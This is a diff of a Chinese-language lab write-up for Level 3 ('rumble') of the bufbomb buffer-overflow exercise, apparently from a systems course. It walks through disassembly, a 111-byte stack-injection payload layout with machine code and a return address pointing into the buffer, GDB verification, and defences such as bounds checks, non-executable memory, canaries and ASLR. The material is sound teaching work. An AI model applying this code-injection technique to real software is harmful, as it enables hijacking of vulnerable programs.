@@ -1,8 +1,8 @@
-# rumble（扩展）字符串长度和容量为什么不同？
+# rumble（扩展）：字符串长度和容量为什么不同？
 
-[实验五](../实验五.pdf)的扩展题 rumble 对应[缓冲区溢出攻击实验说明](../materials/题目_缓冲区溢出攻击.pdf)的 Level 3。原题要给 `rumble(char *str)` 传入一个字符串参数，使 `eval2equal(str, cookie)` 返回真。这需要在栈上放两样东西：准备参数的机器码，以及 `str` 指向的字符序列。下面的地址、寄存器和运行结果来自 2026-12-26 在 SSH 服务器上对 `materials/bufbomb`（userid `20241003223`，cookie `0x6a64d17e`）的复核。
+[实验五](../实验五.pdf)的扩展题 rumble 对应[缓冲区溢出攻击实验说明](../materials/题目_缓冲区溢出攻击.pdf)的 Level 3。原题给 `rumble(char *str)` 传入一个字符串，要求 `eval2equal(str, cookie)` 返回真。这需要把准备参数的机器码和字符串内容一起安排到栈上。下面的地址、寄存器和运行结果来自 2026-12-26 的 SSH 复核，userid 为仓库默认的 `20241003223`，cookie 为 `0x6a64d17e`。命令都在 `labs/lab05` 目录运行。
 
-## rumble 要比较的字符串是什么
+## 1. 先看 `rumble` 拿什么和 cookie 比较
 
 ```sh
 objdump -M att --no-show-raw-insn --disassemble=rumble materials/bufbomb
@@ -10,97 +10,62 @@ objdump -M att --no-show-raw-insn --disassemble=rumble materials/bufbomb
 
 ```asm
 08049514 <rumble>:
- 8049514: push   %ebp
- 8049515: mov    %esp,%ebp
- 8049517: sub    $0x8,%esp
  804951a: mov    0x804d1a0,%eax
  804951f: sub    $0x8,%esp
  8049522: push   %eax
  8049523: push   0x8(%ebp)
  8049526: call   80494ae <eval2equal>
- 804952b: add    $0x10,%esp
  804952e: test   %eax,%eax
  8049530: je     8049554 <rumble+0x40>
- 8049532: sub    $0x8,%esp
- 8049535: push   0x8(%ebp)
- 8049538: push   $0x804b0e8
- 804953d: call   8049060 <printf@plt>
- 8049542: add    $0x10,%esp
- 8049545: sub    $0xc,%esp
+ ...
  8049548: push   $0x3
  804954a: call   8049dbb <validate>
- 804954f: add    $0x10,%esp
- 8049552: jmp    8049567 <rumble+0x53>
- 8049554: sub    $0x8,%esp
- 8049557: push   0x8(%ebp)
- 804955a: push   $0x804b10c
- 804955f: call   8049060 <printf@plt>
- 8049564: add    $0x10,%esp
- 8049567: sub    $0xc,%esp
- 804956a: push   $0x0
+ ...
  804956c: call   8049130 <exit@plt>
 ```
 
-`rumble` 用 `0x8(%ebp)` 指向的字符串和 `0x804d1a0` 处的 cookie 调用 `eval2equal`。返回非零时打印 `0x804b0e8` 处的 `"Rumble!: You called rumble(\"%s\")\n"` 并调用 `validate(3)`；返回零时打印 `0x804b10c` 处的 `"Misfire: You called rumble(\"%s\")\n"`。两个分支最后都 `exit(0)`。
+`0x8(%ebp)` 是字符串地址 `str`，`0x804d1a0` 是 cookie。返回非零时打印 `0x804b0e8` 处的 `"Rumble!: You called rumble(\"%s\")\n"` 并调用 `validate(3)`；返回零时打印 `0x804b10c` 处的 `"Misfire: You called rumble(\"%s\")\n"`。两条路径最后都 `exit(0)`。所以成功与否要看 `Rumble!` 消息和 `VALID`，不能只看退出码。
 
-`eval2equal` 的完整逻辑是：
+## 2. 用 `eval2equal` 的格式串查出该传什么
 
-```sh
-objdump -M att --no-show-raw-insn --disassemble=eval2equal materials/bufbomb
+在 GDB 里读 `eval2equal` 使用的格式串：
+
+```gdb
+x/s 0x804b0e3
 ```
 
+```text
+0x804b0e3:	"%.8X"
+```
+
+`eval2equal` 后面的关键指令是：
+
 ```asm
-080494ae <eval2equal>:
- 80494ae: push   %ebp
- 80494af: mov    %esp,%ebp
- 80494b1: sub    $0x48,%esp
- 80494b4: call   8049230 <random@plt>
- 80494b9: mov    %eax,%ecx
- 80494bb: mov    $0x5397829d,%edx
- 80494c0: mov    %ecx,%eax
- 80494c2: imul   %edx
- 80494c4: sar    $0x4,%edx
- 80494c7: mov    %ecx,%eax
- 80494c9: sar    $0x1f,%eax
- 80494cc: sub    %eax,%edx
- 80494ce: mov    %edx,%eax
- 80494d0: imul   $0x31,%eax,%eax
- 80494d3: sub    %eax,%ecx
- 80494d5: mov    %ecx,%eax
- 80494d7: mov    %eax,%edx
- 80494d9: lea    -0x47(%ebp),%eax
- 80494dc: add    %edx,%eax
- 80494de: mov    %eax,-0xc(%ebp)
- 80494e1: sub    $0x4,%esp
  80494e4: push   0xc(%ebp)
  80494e7: push   $0x804b0e3
  80494ec: push   -0xc(%ebp)
  80494ef: call   8049200 <sprintf@plt>
- 80494f4: add    $0x10,%esp
- 80494f7: sub    $0x4,%esp
+ ...
  80494fa: push   $0x9
  80494fc: push   -0xc(%ebp)
  80494ff: push   0x8(%ebp)
  8049502: call   80490b0 <memcmp@plt>
- 8049507: add    $0x10,%esp
  804950a: test   %eax,%eax
  804950c: sete   %al
  804950f: movzbl %al,%eax
- 8049512: leave
- 8049513: ret
 ```
 
-`random()` 的返回值经过乘法、移位和 `imul $0x31` 之后减去乘积，得到它除以 49 的余数；这个余数决定格式化串写到 `-0x47(%ebp)` 起第几个字节。`sprintf` 用 `0xc(%ebp)` 的 cookie 和 `0x804b0e3` 处的格式 `"%.8X"` 生成字符串，再用 `memcmp(0x8(%ebp), -0xc(%ebp), 9)` 与传入的字符串比较 9 个字节。`%.8X` 的效果是 8 位大写十六进制、不足补零、不带 `0x` 前缀；比较的第 9 字节是结尾零。因此本次应传入：
+`0xc(%ebp)` 是传入的 cookie，`%.8X` 让它变成 8 位大写十六进制、不足补零且不带 `0x` 的文本，后面再跟零字节；`memcmp` 比较 9 个字节，正好是 8 个字符加结束零。因此本次 cookie `0x6a64d17e` 对应的字符串是：
 
 ```text
 6A64D17E
 ```
 
-小写十六进制 `6a64d17e` 或没有补零的写法都不符合 `%.8X` 的输出。
+小写形式或者少一位零都不符合 `%.8X` 的输出。`eval2equal` 开头还用 `random()` 在 `-0x47(%ebp)` 附近选一个位置放格式化串；那个地址只是 `sprintf` 的临时目标，比较的内容仍是上面这 9 个字节。
 
-## 先执行代码，再由代码传参数
+## 3. 把字符串放到返回地址之后的栈上
 
-仍然先利用 getbuf 的 107 字节偏移覆盖返回地址；这次返回地址写缓冲区首地址 `0x55683359`，让处理器执行放在缓冲区里的指令。缓冲区里的代码（前 16 个字节）做三件事：
+沿用前两关的 107 字节偏移：把返回地址改为缓冲区首地址 `0x55683359`，让缓冲区里的机器码把参数压栈。这次代码只用前 16 个字节：
 
 ```text
 push 0x556833b1      # 字符串地址：0x55683359 + 88
@@ -109,11 +74,17 @@ push 0x08049514       # rumble 入口
 ret
 ```
 
-执行过程是这样的：`getbuf` 的 `ret` 跳到 `0x55683359` 后，`%esp` 指向 `getbuf` 调用者的旧栈帧上方。三条 `push` 依次把字符串地址、0 和 `rumble` 的入口压栈，`ret` 把 `rumble` 的入口弹进 `%eip`，此时 `%esp` 正指向那个 0。`rumble` 的序言压入旧 `%ebp` 并 `mov %esp,%ebp` 后，`0x8(%ebp)` 正好是第一个 `push` 的 0x556833b1，也就是字符串首地址；0 则是 `rumble` 的返回地址槽，因为 `rumble` 最后调用 `exit(0)`，这个槽用不到。
+`getbuf` 的 `ret` 跳到 `0x55683359` 后，三条 `push` 把字符串地址、0 和 `rumble` 的入口依次压栈；`ret` 把入口弹出到 `%eip`，这时 `%esp` 正指向那个 0。`rumble` 的序言 `push %ebp; mov %esp,%ebp` 之后，`0x8(%ebp)` 正好是第一个 `push` 的 `0x556833b1`，也就是字符串首地址。0 是 `rumble` 的返回地址槽；`rumble` 最后调用 `exit(0)`，这个槽不会被用到。
 
-整个输入仍是 111 字节：偏移 0–15 是机器码，16–87 是 `0x90`（NOP），偏移 88–96 是 `6A64D17E\0` 共 9 字节，97–106 仍是 NOP，107–110 是返回地址 `59 33 68 55`。这里的 88 不是任意选的。**把字符串放在偏移 32 时，`eval2equal` 仍能返回真、`validate` 也打印了 `VALID`，但随后 `printf` 的栈帧把字符串覆盖成了乱码**，终端上不再是 `Rumble!: You called rumble("6A64D17E")`。本次复核把字符串改到偏移 88，`0x556833b1` 的内容一直保持到打印完成，消息才与题面要求一致。这个位置与编译器生成的栈使用方式有关，换编译器或选项后应重新检查。
+输入按偏移排列是：0–15 是机器码，16–87 是 NOP，88–96 是 `6A64D17E\0` 共 9 字节，97–106 仍填 NOP，107–110 写返回地址 `59 33 68 55`。总长度仍为 111 字节。
 
-## 用原程序验证
+## 4. 把字符串从偏移 32 挪到 88，消息才不再被覆盖
+
+复核时曾把字符串放在偏移 32：`eval2equal` 仍然返回真，`validate(3)` 也打印了 `VALID`，但随后 `printf` 输出的 `Rumble!` 行是乱码，字符串被覆盖了。原因在后面的 `printf`：它用 `0x8(%ebp)` 指向的字符串作为 `%s` 参数，同时自己的调用也会使用这块栈；位于较低地址的字符串在打印前被写坏。`VALID` 只说明比较已经成功，不能说明成功消息正确。
+
+把 `string_offset` 改为 88 后，字符串在 `0x556833b1`，到 `printf` 完成仍保持原样，才得到题面要求的完整消息。这个位置与编译器的栈使用方式有关，换编译器或选项后应重新检查。
+
+## 5. 用 `bufbomb` 验证
 
 ```sh
 cd labs/lab05
@@ -132,11 +103,11 @@ NICE JOB!
 exit=0
 ```
 
-注意消息里的字符串是大写 `6A64D17E`，且 `VALID` 后面的 `NICE JOB!` 也出现；只看 `VALID` 不够，因为旧位置的输入也能让 `validate(3)` 被调用，但打印出来的字符串不对。
+注意 `Rumble!` 行里的字符串是大写 `6A64D17E`，且 `VALID` 后面还有 `NICE JOB!`。只搜 `VALID` 还不够：偏移 32 的输入也曾经让 `validate(3)` 通过，但打印出的字符串不对。
 
-## 在 GDB 中核对字符串和返回值
+## 6. 在 GDB 里核对字符串地址和返回值
 
-`0x8049526` 是 `call eval2equal`，`0x804952e` 是它返回后的下一条指令。停在这两处并读取传给函数的字符串：
+`0x8049526` 是 `call eval2equal`，`0x804952e` 是它返回后的下一条指令：
 
 ```gdb
 set pagination off
@@ -152,7 +123,7 @@ x/s *(char**)($ebp+8)
 continue
 ```
 
-这次运行的关键输出：
+关键输出：
 
 ```text
 Breakpoint 1, 0x08049526 in rumble ()
@@ -165,14 +136,23 @@ $1 = 1
 0x556833b1 <_reserved+1033137>:	"6A64D17E"
 ```
 
-第一处断点在 `call` 指令之前，`$esp` 的最上方是刚压入的第一个实参 `0x556833b1`，`x/s` 显示字符串内容，`x/16bx` 显示第 9 个字节是零。第二处断点处 `%eax = 1`，说明 `eval2equal` 的两个参数相等；此时从 `0x8(%ebp)` 再读一次字符串仍是 `6A64D17E`。继续运行后 `printf` 打印正确消息，随后 `validate(3)` 输出 `VALID`。
+第一处停在 `call` 之前，`$esp` 最上方是刚压入的第一个实参 `0x556833b1`；`x/s` 显示字符串，`x/16bx` 显示第 9 个字节是零。第二处 `%eax = 1`，表示 `eval2equal` 的两个参数相等；从 `0x8(%ebp)` 再读一次，仍是 `6A64D17E`。继续运行后 `printf` 打印正确消息，随后 `validate(3)` 输出 `VALID`。
 
-## 长度、容量和终止零
+## 7. `6A64D17E` 后面的零，为什么也参与比较
 
-这里“字符串内容”依赖零字节终止：`rumble` 的 `%s` 以及 `eval2equal` 的 `memcmp` 都读到 `6A64D17E` 后面的 0 才结束。`eval2equal` 的比较长度固定为 9，正好是 8 个字符加 1 个结束零；少写这个零或者把它后面的字节改成非零，`memcmp` 和 `%s` 的结果都会变。这也解释了为什么“长度”与“分配了多大的缓冲区”是不同概念：长度是到第一个零为止的字节数，容量是缓冲区可以容纳的空间；本题的缓冲区有 103 字节，但字符串部分只占 9 字节。越界攻击根本不需要用到这 103 字节的容量检查，因为 `getbuf` 调用的 `Gets` 不受容量限制。
+在 GDB 里用 `x/16bx 0x556833b1` 看那 16 个字节，可以看到第 9 个字节是 `0x00`：
 
-## 这一关的防御
+```text
+0x556833b1:	0x36	0x41	0x36	0x34	0x44	0x31	0x37	0x45
+0x556833b9:	0x00	0x90	0x90	0x90	0x90	0x90	0x90	0x00
+```
 
-根因仍然是 `getbuf` 的无边界复制，让返回地址能指向栈上的机器码；同时 `launcher` 的 `mmap` 给了这块内存 `PROT_EXEC`（GDB 的 `info proc mappings` 显示 `0x55587000`–`0x55687000` 为 `rwxp`），所以注入的代码能运行。用 `fgets` 并检查长度可直接阻止溢出；撤销 mmap 的可执行权限会阻止执行栈上的机器码；栈金丝雀、PIE、ASLR 则会分别增加改写返回地址和猜中地址的难度。`eval2equal` 自己也做了字符串比较，但它只能在控制流到达 `rumble` 之后检查参数；若 `getbuf` 能任意改栈，这个检查之外还有更多可被利用的入口。`%.8X` 是格式转换，不检查输入的长度或来源；参数验证和内存边界检查是两件不同的事。
+`memcmp` 的长度参数是 9，`rumble` 打印时 `%s` 也要读到这个零才结束。少写这个零、或者把它改成别的数，比较和打印都会变。这也说明“长度”与“容量”不是一回事：字符串的有效长度是到第一个零为止的字节数，这里是 8 个字符；含结束零要占 9 字节；而 `getbuf` 的缓冲区有 103 字节容量。`Gets` 并不接收这 103 字节的上限，字符串放在哪里、旁边覆盖了哪些槽，都由输入自己决定。
 
-[源码](make_payload.py) · [配套的简短说明](../details/t04-rumble.md) · [上题](../t03-bang/README.md) · [实验目录](../README.md)
+## 8. 哪些防线能挡住这一关？
+
+再用 GDB 的 `info proc mappings` 看缓冲区所在区域：`0x55587000`–`0x55687000` 的权限是 `rwxp`（`GNU_STACK` 标记的 `RW` 说的是另一个区域）。这块可执行映射让 `ret` 到缓冲区的机器码能够运行；联系 `getbuf` 的 `lea -0x67(%ebp)` 和没有长度上限的 `Gets`，返回地址和栈参数都能由输入安排。
+
+把 `Gets` 换成有长度参数的输入函数并检查长度，能直接阻止越界写；撤销这段映射的 `PROT_EXEC` 可以阻止执行栈上的机器码；栈金丝雀、PIE 和 ASLR 分别让改写返回地址和写死地址更难过关。`eval2equal` 的字符串比较只在控制流到达 `rumble` 之后才执行，它不能替代 `getbuf` 的边界检查；`%.8X` 也只是格式转换，不检查内容的来源。
+
+[源码](make_payload.py) · [配套说明](../details/t04-rumble.md) · [上题](../t03-bang/README.md) · [实验目录](../README.md)
